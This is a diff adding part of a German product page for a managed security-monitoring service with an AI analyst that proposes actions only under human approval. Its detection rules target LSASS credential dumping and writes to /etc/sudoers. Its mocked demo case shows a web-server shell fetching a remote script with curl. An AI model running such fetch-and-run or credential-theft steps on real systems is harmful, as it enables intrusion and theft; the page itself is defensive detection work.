+<path d="M622 176l24 42h-48z" fill="var(--route)" stroke="var(--land)" stroke-width="4"/><text x="588" y="160">Talon</text><text class="r" x="660" y="206">untersucht</text>
+<g transform="translate(655 338)"><path d="M-34 0H34" stroke="var(--land)" stroke-width="20"/><path d="M-32 0H32" stroke="#13242e" stroke-width="13"/><path d="M-32 0H32" stroke="#fff" stroke-width="8" stroke-dasharray="10 10"/></g><text x="608" y="345" text-anchor="end">Freigabe</text><text class="r" x="608" y="365" text-anchor="end">durch Menschen</text>
+<circle class="dot" cx="610" cy="455" r="12"/><text x="560" y="500">Velociraptor</text><text class="r" x="560" y="520">handelt am Endpunkt</text>
+</svg></div>
+</header>
+
+<main>
+<section class="band" id="fall">
+<h2>Vom Ereignis bis zur Freigabe, an einem Fall gezeigt</h2>
+<p class="lead">Wählen Sie ein System und entscheiden Sie am Ende selbst.</p>
+<div class="pick" id="pick"></div>
+<div class="case"><ol class="steps" id="steps"></ol>
+<div class="gate" aria-live="polite"><h3>Talon schlägt eine Maßnahme vor</h3><p id="why"></p><dl id="dl"></dl><p class="out" id="out"></p><div class="acts"><button id="yes">Freigeben</button><button id="no" class="alt">Ablehnen</button></div></div></div>
+<p class="note">Nachgestellter Fall mit erfundenen Hosts und Adressen. Die Schaltflächen lösen nichts aus.</p>
+</section>
+
+<section class="band sea" id="stack">
+<h2>Sieben Werkzeuge, jedes mit einer klaren Aufgabe</h2>
+<div class="stack7" id="s7"></div>
+</section>
+
+<section class="band" id="regeln">
+<h2>Eigene Regeln, abgestimmt auf Ihre Umgebung</h2>
+<p class="lead">Standardregeln kennen Ihre Server nicht. Wir schreiben eigene Erkennungen, ordnen sie MITRE ATT&amp;CK zu und nehmen heraus, was bei Ihnen zum Normalbetrieb gehört.</p>
+<div class="two">
+<div><h3>Wazuh-Regel auf Sysmon-Daten</h3><p>Schlägt an, wenn ein Prozess mit typischen Rechten zum Auslesen von Passwörtern auf LSASS zugreift.</p>
+<pre><code>&lt;group name="custom,sysmon,"&gt;
+  &lt;rule id="<i>100210</i>" level="<i>13</i>"&gt;
+    &lt;if_group&gt;sysmon_event_10&lt;/if_group&gt;
+    &lt;field name="win.eventdata.targetImage"
+           type="pcre2"&gt;<i>(?i)\\lsass\.exe$</i>&lt;/field&gt;
+    &lt;field name="win.eventdata.grantedAccess"
+           type="pcre2"&gt;<i>(?i)^0x(1010|1410|1438)$</i>&lt;/field&gt;
+    &lt;description&gt;Zugriff auf LSASS-Speicher durch
+      $(win.eventdata.sourceImage)&lt;/description&gt;
+    &lt;mitre&gt;&lt;id&gt;<i>T1003.001</i>&lt;/id&gt;&lt;/mitre&gt;
+  &lt;/rule&gt;
+&lt;/group&gt;</code></pre></div>
+<div><h3>Tetragon-Policy im Linux-Kernel</h3><p>Meldet jeden Schreibzugriff auf die sudo-Konfiguration, samt Prozess und Elternprozess.</p>
+<pre><code>apiVersion: cilium.io/v1alpha1
+kind: TracingPolicy
+metadata:
+  name: <i>sudoers-write</i>
+spec:
+  kprobes:
+  - call: <i>security_file_permission</i>
+    syscall: false
+    args:
+    - { index: 0, type: file }
+    - { index: 1, type: int }
+    selectors:
+    - matchArgs:
+      - index: 0
+        operator: Prefix
+        values: [<i>"/etc/sudoers"</i>]
+      - index: 1
+        operator: Equal
+        values: [<i>"2"</i>]  # Schreiben</code></pre></div>
+</div></section>
+
+<section class="band ctl" id="kontrolle">
+<h2>Wie viel die KI selbst tun darf, legen Sie fest</h2>
+<p class="lead">Automatisches Sammeln am Endpunkt ist anfangs ausgeschaltet. Es wird je Kunde und Art der Aktion in Stufen geöffnet.</p>
+<div class="lv">
+<div style="min-height:170px"><h3>Aus</h3><p>Talon arbeitet nur mit vorhandenen Daten.</p></div>
+<div style="min-height:205px"><h3>Probelauf</h3><p>Das System hält fest, was es getan hätte. Ausgeführt wird nichts.</p></div>
+<div style="min-height:240px"><h3>Vorschlag</h3><p>Jede Aktion wartet auf die Freigabe durch einen Menschen.</p></div>
+<div style="min-height:275px"><h3>Automatisch</h3><p>Zugelassene Abfragen, etwa die Prozessliste, laufen ohne Rückfrage und mit festen Obergrenzen.</p></div>
+</div>
+<div class="facts">
+<div><h3>Isolieren nur mit Freigabe</h3><p>Einen Host vom Netz nehmen kann Talon nur vorschlagen. Ausgeführt wird es unter dem Namen der Person, die zustimmt.</p></div>
+<div><h3>Alles im Protokoll</h3><p>Freigaben, Ablehnungen und ausgeführte Aktionen stehen mit Person und Zeitpunkt im Audit-Log.</p></div>
+<div><h3>Mandanten getrennt</h3><p>Analysten sehen nur die Kunden, die ihnen zugewiesen sind. Das gilt auch für ihre Fragen an Talon.</p></div>
+</div></section>
+
+<section class="band" id="anschluss">
+<h2>Was auf Ihren Systemen läuft</h2>
+<div class="os">
+<div><h3>Windows</h3><ul><li>Wazuh-Agent</li><li>Sysmon mit abgestimmter Konfiguration</li><li>Velociraptor-Client</li></ul></div>
+<div><h3>Linux</h3><ul><li>Wazuh-Agent</li><li>Tetragon mit eigenen Policies</li><li>Velociraptor-Client</li></ul></div>
+<div><h3>Netzwerk und Cloud</h3><ul><li>Firewalls per Syslog an Graylog</li><li>Microsoft 365 über Wazuh</li><li>Weitere Quellen nach Absprache</li></ul></div>
+</div></section>
+
+<section class="band cta" id="kontakt">
+<h2>Zeigen Sie uns Ihre Umgebung, wir zeigen Ihnen die Lücken</h2>
+<p class="lead">Im Erstgespräch klären wir, welche Systeme Sie betreiben, welche Logs schon vorhanden sind und welche Erkennungen zuerst lohnen.</p>
+<a class="mail" id="mail" href="mailto:kontakt@example.com">kontakt@example.com</a>
+<div class="acts"><button id="copy">Adresse kopieren</button></div>
+</section>
+</main>
+<footer class="band"><p>Wazuh, Graylog, SOCFortress, Velociraptor, Sysmon und Tetragon sind Namen oder Marken ihrer jeweiligen Inhaber.</p><div><a href="#impressum" id="impressum">Impressum</a><a href="#datenschutz" id="datenschutz">Datenschutz</a></div></footer>
+
+<script>{
+const $=i=>document.getElementById(i);
+const stack=[
+["Sysmon","Sensor für Windows","Zeichnet Prozessstarts mit Befehlszeile, Netzwerkverbindungen und Zugriffe auf andere Prozesse auf. Das normale Windows-Protokoll zeigt davon nur einen Teil."],
+["Tetragon","Sensor für Linux und Container","Beobachtet über eBPF direkt im Kernel, welche Prozesse starten und was sie an Dateien und im Netzwerk tun."],
+["Wazuh","Erkennung","Sammelt die Ereignisse über einen Agenten ein und prüft sie gegen Standardregeln und unsere eigenen."],
+["Graylog","Log-Verarbeitung","Vereinheitlicht Felder, sortiert Ereignisse nach Kunde und löst die Alarme aus. Nimmt auch Firewalls und andere Syslog-Quellen auf."],
+["SOCFortress CoPilot","Zentrale Oberfläche","Hier laufen Alarme, Fälle, Assets, Freigaben und Berichte zusammen. Kunden bekommen ein eigenes Portal."],
+["Talon","KI-Analyst","Liest Alarm, Umfeld und frühere Berichte, bewertet die Schwere und schreibt einen Bericht mit Indikatoren und nächsten Schritten. Rückfragen beantwortet er im Chat."],
+["Velociraptor","Forensik und Reaktion","Holt Prozesslisten, Netzwerkverbindungen oder einzelne Dateien vom Endpunkt und isoliert ihn nach Freigabe."]];
+$('s7').innerHTML=stack.map(([n,r,t])=>`<article><h3>${n}<span>${r}</span></h3><p>${t}</p></article>`).join('');
+const cases=[
+{n:"Windows: Zugriff auf Passwörter",h:"WS-BUCHHALTUNG-07",why:"Ein unbekanntes Programm hat LSASS ausgelesen und spricht mit einer externen Adresse. Gestohlene Zugangsdaten sind wahrscheinlich.",s:[
+["Sysmon","Ein Programm aus dem Temp-Ordner öffnet den Speicher von LSASS.","Event 10 · upd.exe → lsass.exe · 0x1410"],
+["Wazuh","Unsere Regel erkennt das Muster.","Regel 100210 · Level 13 · T1003.001"],
+["Graylog","Das Ereignis wird dem Kunden zugeordnet und löst einen Alarm aus.",""],
+["CoPilot","Der Alarm erscheint in der Oberfläche und geht automatisch an Talon.",""],
+["Velociraptor","Talon fragt Prozesse und Verbindungen des Hosts ab, soweit freigeschaltet.","Windows.System.Pslist · Windows.Network.Netstat"],
+["Talon","Der Bericht verbindet beides: upd.exe wurde aus Outlook gestartet und hält eine Verbindung nach außen.","Schwere: Kritisch · 203.0.113.44:443"]]},
+{n:"Linux: Shell aus dem Webserver",h:"web-03",why:"Der Webserver hat eine Shell gestartet, die Code aus dem Internet lädt. Das spricht für eine ausgenutzte Lücke.",s:[
+["Tetragon","nginx startet eine Shell, die ein Skript nachlädt.","process_exec · nginx → sh → curl 198.51.100.23/a.sh"],
+["Wazuh","Unsere Regel erkennt die Prozesskette.","Regel 100340 · Level 12 · T1059.004"],
+["Graylog","Das Ereignis wird dem Kunden zugeordnet und löst einen Alarm aus.",""],
+["CoPilot","Der Alarm erscheint in der Oberfläche und geht automatisch an Talon.",""],
+["Velociraptor","Talon fragt Prozesse und Verbindungen des Hosts ab, soweit freigeschaltet.","Linux.Sys.Pslist · Linux.Network.Netstat"],
+["Talon","Der Bericht zeigt: Das Skript läuft noch und verbindet sich alle 60 Sekunden mit derselben Adresse.","Schwere: Kritisch · 198.51.100.23:80"]]}];
+const show=i=>{const c=cases[i];
+$('pick').querySelectorAll('button').forEach((b,j)=>b.setAttribute('aria-pressed',i===j));
+$('steps').innerHTML=c.s.map(([w,t,d])=>`<li><b>${w}</b><div>${t}${d?`<code>${d}</code>`:''}</div></li>`).join('');
+$('why').textContent=c.why;$('dl').innerHTML=`<dt>Aktion</dt><dd>Host vom Netz isolieren</dd><dt>Ziel</dt><dd>${c.h}</dd><dt>Angefragt von</dt><dd>Analyst im Chat</dd>`;
+$('out').textContent='Wartet auf Ihre Entscheidung.';$('yes').disabled=$('no').disabled=false;$('yes').hidden=$('no').hidden=false;
+$('yes').onclick=()=>done(`Freigegeben. Velociraptor isoliert ${c.h}, die Aktion steht unter Ihrem Namen im Audit-Log.`);
+$('no').onclick=()=>done('Abgelehnt. Am Host ändert sich nichts, die Entscheidung steht im Audit-Log.')};
+const done=t=>{$('out').textContent=t;$('yes').hidden=$('no').hidden=true};
+$('pick').innerHTML=cases.map(c=>`<button type="button">${c.n}</button>`).join('');
+$('pick').querySelectorAll('button').forEach((b,i)=>b.onclick=()=>show(i));show(0);
+$('copy').onclick=async()=>{try{await navigator.clipboard.writeText($('mail').textContent);$('copy').textContent='Kopiert'}catch{$('copy').textContent='Bitte oben markieren und kopieren'}};
+}</script></body></html>
